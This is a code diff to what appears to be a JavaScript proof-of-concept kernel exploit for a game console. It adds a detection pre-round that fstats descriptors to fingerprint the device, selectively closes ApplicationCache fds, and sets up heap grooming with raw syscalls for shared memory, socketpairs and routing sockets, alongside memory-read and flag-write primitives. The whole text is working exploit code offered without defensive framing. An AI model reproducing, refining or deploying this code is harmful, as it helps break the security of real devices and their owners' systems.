@@ -50,7 +50,8 @@
 // hit+39 expecting 0x11223344. If testOk, phase write does actual flags via dmapAlias;
 // then verify static S slots, restore tableB/root checks, cleanup. Rounds72.
 const P1410_ROUNDS = 280;
-globalThis.POC_ROUNDS = P1410_ROUNDS;
+// Smart-close adds a detection pre-round, so the groom needs one extra round.
+globalThis.POC_ROUNDS = P1410_ROUNDS + (globalThis.CLOSE_APPCACHE !== false ? 1 : 0);
 
 const P1410_MAGIC = 0x1122334455667788n;
 const P1410_ELF_LEN = 394568;
@@ -626,27 +627,33 @@ function p1410ScanTargets(scan, label, q) {
 }
 
 function poc_run() {
-  const t = native_context.targets, R = globalThis.POC_ROUND;
+  const t = native_context.targets;
   const q = p1410;
+  const SC = (globalThis.CLOSE_APPCACHE !== false);   // smart-close branch (default on)
+  const rawR = globalThis.POC_ROUND;
+  if (SC && rawR === 0) {
+    // Smart-close DETECTION pre-round: fstat the pristine baseline fds before our opens.
+    const plan = [];
+    for (let fd = 0; fd <= 15; fd++) plan.push(p1410S(189, [fd, q.statBuf + fd * 0x80], 'fst' + fd));
+    plan.push(p1410E());
+    q.ridx = {}; plan.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
+    return plan;
+  }
+  const R = SC ? rawR - 1 : rawR;
   if (R === 0) {
-    // A/B force-14: close the Guide's ApplicationCache.db fds (5/8/9) before our
-    // own opens so firstDup reverts 17->14. Gated on globalThis.FORCE_FD14, which
-    // host.py sets ONLY for IPs known to be firstDup=17 (where this is validated
-    // safe). Native-14 / unknown consoles never get the flag -> byte-identical.
-    const _fd14 = (typeof globalThis !== 'undefined' && globalThis.FORCE_FD14 === true);
-    const plan = [
-      ...(_fd14 ? [p1410S(6, [5], 'closeAC0'), p1410S(6, [8], 'closeAC1'), p1410S(6, [9], 'closeAC2')] : []),
-      p1410S(5, [q.gcPath, 2], 'open_gc'),
-      p1410S(482, [1, P1410_SHMT | P1410_SHMBIG, 0x180], 'shm'),
-      p1410S(482, [1, P1410_SHMT, 0x180], 'xfer'),
-      p1410S(482, [1, P1410_SHMT | P1410_SHMBIG, 0x180], 'shm2'),
-      p1410S(135, [1, 1, 0, q.sv], 'socketpair'),
-      p1410S(5, [q.zeroPath, 0], 'open_zero'),
-      p1410S(97, [17, 3, 0], 'rtm_socket'),
-      p1410E(),
-    ];
-    // Console detector (read-only): fstat fds 0..23 into statBuf. See probe757 for notes.
-    if (globalThis.CONSOLE_DETECT !== false) {
+    const plan = [];
+    // SMART CLOSE (before our opens): only the fstat-confirmed appcache fds (q.appcacheFds,
+    // set in the detection pre-round). Slim-transient 17 -> 14; native-14/fat untouched.
+    if (SC && q.doClose && q.appcacheFds) for (const fd of q.appcacheFds) plan.push(p1410S(6, [fd], 'closeAC' + fd));
+    plan.push(p1410S(5, [q.gcPath, 2], 'open_gc'));
+    plan.push(p1410S(482, [1, P1410_SHMT | P1410_SHMBIG, 0x180], 'shm'));
+    plan.push(p1410S(482, [1, P1410_SHMT, 0x180], 'xfer'));
+    plan.push(p1410S(482, [1, P1410_SHMT | P1410_SHMBIG, 0x180], 'shm2'));
+    plan.push(p1410S(135, [1, 1, 0, q.sv], 'socketpair'));
+    plan.push(p1410S(5, [q.zeroPath, 0], 'open_zero'));
+    plan.push(p1410S(97, [17, 3, 0], 'rtm_socket'));
+    plan.push(p1410E());
+    if (!SC && globalThis.CONSOLE_DETECT !== false) {
       for (let fd = 0; fd <= 15; fd++) plan.push(p1410S(189, [fd, q.statBuf + fd * 0x80], 'fst' + fd));
     }
     q.ridx = {}; plan.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
@@ -1309,10 +1316,33 @@ function poc_run() {
 }
 
 function poc_done() {
-  const v = globalThis.POC_PREV, R = globalThis.POC_ROUND;
+  const v = globalThis.POC_PREV;
   const q = p1410;
   const num = (x) => (x === null || x === undefined ? -2 : Number(BigInt.asIntN(64, x)));
   const rv = (tag) => num(v[q.ridx[tag]]);
+  const SC = (globalThis.CLOSE_APPCACHE !== false);
+  const rawR = globalThis.POC_ROUND;
+  if (SC && rawR === 0) {
+    const T = { 0x8000: 'r', 0xc000: 's', 0x2000: 'c', 0x1000: 'p', 0x4000: 'd', 0x6000: 'b', 0xa000: 'l' };
+    let prof = '', reg = [], appFds = [], haveShm = false;
+    try {
+      const all = read_buffer(q.statBuf, 0x800);
+      for (let fd = 0; fd <= 15; fd++) {
+        const o = fd * 0x80, mode = all[o + 8] | (all[o + 9] << 8);
+        if (mode === 0) { prof += '.'; continue; }
+        const ifmt = mode & 0xf000; prof += (T[ifmt] || '?');
+        if (ifmt === 0x8000 && fd >= 4) {
+          let sz = 0; for (let i = 0; i < 6; i++) sz += all[o + 0x48 + i] * Math.pow(256, i);
+          reg.push(fd + ':' + sz); appFds.push(fd); if (sz === 32768) haveShm = true;
+        }
+      }
+    } catch (e) { prof = 'err'; }
+    q.doClose = (haveShm && appFds.length >= 2);
+    q.appcacheFds = q.doClose ? appFds : [];
+    p1410Sync('CONSOLE_PRE', `smartClose=${q.doClose ? 1 : 0}|close=${q.appcacheFds.join(',')}|reg=${reg.join(',')}|prof=${prof}`);
+    return false;
+  }
+  const R = SC ? rawR - 1 : rawR;
   if (R === 0) {
     q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2'); q.zeroFd = rv('open_zero'); q.rtmFd = rv('rtm_socket');
     try { const b = read_memory(q.sv, 8, 'P1410SV'); q.sv0 = p1410U32(b, 0); q.sv1 = p1410U32(b, 4); } catch (e) {}
@@ -1346,7 +1376,13 @@ function poc_done() {
     // Console nativity detector (log-only; CONSOLE_DETECT=false disables). fstat sweep fingerprints
     // fd identity; appcache/localStorage triple = regular files (one -shm=32768B) among char/socket
     // baseline => removable (slim-transient) at fD=17; absent => native fat. st_mode@24, st_size@96.
-    if (globalThis.CONSOLE_DETECT !== false && !q.consoleDetected) {
+    if (SC && !q.consoleDetected) {
+      q.consoleDetected = true;
+      const fdp = q.firstDup;
+      const verdict = q.doClose ? 'slim-transient' : (fdp === 14 ? 'slim' : fdp === 17 ? 'fat' : 'unknown');
+      p1410Sync('CONSOLE_DETECT', `verdict=${verdict}|firstDup=${fdp}|closed=${q.doClose ? 1 : 0}|gc=${q.gcFd}`);
+    }
+    if (!SC && globalThis.CONSOLE_DETECT !== false && !q.consoleDetected) {
       q.consoleDetected = true;
       const fdp = q.firstDup, gc = q.gcFd, shm = q.shmFd, gap = (shm > gc + 1) ? 1 : 0;
       const T = { 0x1000: 'p', 0x2000: 'c', 0x4000: 'd', 0x6000: 'b', 0x8000: 'r', 0xa000: 'l', 0xc000: 's' };
